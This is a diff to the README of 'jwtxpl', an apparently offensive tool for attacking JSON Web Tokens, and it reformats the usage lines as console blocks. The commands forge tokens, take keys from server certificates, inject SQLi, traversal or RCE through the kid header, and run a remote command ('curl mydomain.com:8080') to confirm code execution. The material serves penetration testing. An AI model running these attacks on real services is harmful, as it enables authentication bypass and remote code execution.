@@ -7,7 +7,9 @@ you of what is going on)
 
 JWTs can be signed using a password, use the --specify-key option to specify one:
 
-  - jwtxpl \<token\> -a hs256 -p \<key\>:\<value\> --specify-key \<yourpassword\>
+  ```console
+  jwtxpl <token> -a hs256 -p <key>:<value> --specify-key <yourpassword>
+  ```
 
 ### Get Key From SSL Certs
 
@@ -15,7 +17,9 @@ Sometimes JWTs are signed using the server ssl connection private key. With the 
 passing the server domain as argument, the tool will grab the ssl server cert and will extract the
 public key from it.
 
-  - jwtxpl \<token\> -a hs256 -p \<key\>:\<value\> --auto-try \<domain\>
+  ```console
+  jwtxpl <token> -a hs256 -p <key>:<value> --auto-try <domain>
+  ```
 
 ### Inject The kid Header
 
@@ -26,9 +30,11 @@ and pass as argument the type of attack you want to run (sqli, dirtrv or rce). L
 to pass a key, since exploiting SQLi or Directory Traversal will force the key to use. For RCE you
 don't need that the server validates the token, since the code is executed before.
 
-  - jwtxpl \<token\> -a hs256 -p \<key\>:\<value\> --inject-kid sqli
-  - jwtxpl \<token\> -a hs256 -p \<key\>:\<value\> --inject-kid dirtrv
-  - jwtxpl \<token\> -a hs256 --inject-kid rce
+  ```console
+  jwtxpl <token> -a hs256 -p <key>:<value> --inject-kid sqli
+  jwtxpl <token> -a hs256 -p <key>:<value> --inject-kid dirtrv
+  jwtxpl <token> -a hs256 --inject-kid rce
+  ```
 
 ### Use Custom RCE Payload
 
@@ -36,7 +42,9 @@ Default payload for RCE is a basic sleep, that it's enough to verify if the serv
 token. If you need to run another payload to confirm the RCE, pass the system command you want to run
 to the option --exec-via-kid.
 
-  - jwtxpl \<token\> -a hs256 --exec-via-kid "curl mydomain.com:8080"
+  ```console
+  jwtxpl <token> -a hs256 --exec-via-kid "curl mydomain.com:8080"
+  ```
 
 N.B. This is an RCE and not an OS command injection, since executing system command can be done via a
 ruby method.
@@ -46,7 +54,9 @@ ruby method.
 Sometimes developers just miss to verify the signature. You can exploit that with the --unverified
 option. This will result in the tool appending the original signature to you crafted token.
 
-  - jwtxpl \<token\> -a hs256 -p \<key\>:\<value\> --unverified
+  ```console
+  jwtxpl <token> -a hs256 -p <key>:<value> --unverified
+  ```
 
 ### Verifying a Token
 
@@ -58,4 +68,6 @@ In order to verify the token you have also to specify the algorithm, even if thi
 from the one specified in the jwt (if you provide a different alg, the signature will result
 invalid even with the right key).
 
-jwtxpl \<token\> -a rs256 -V /path/to/key
+```console
+jwtxpl <token> -a rs256 -V /path/to/key
+```
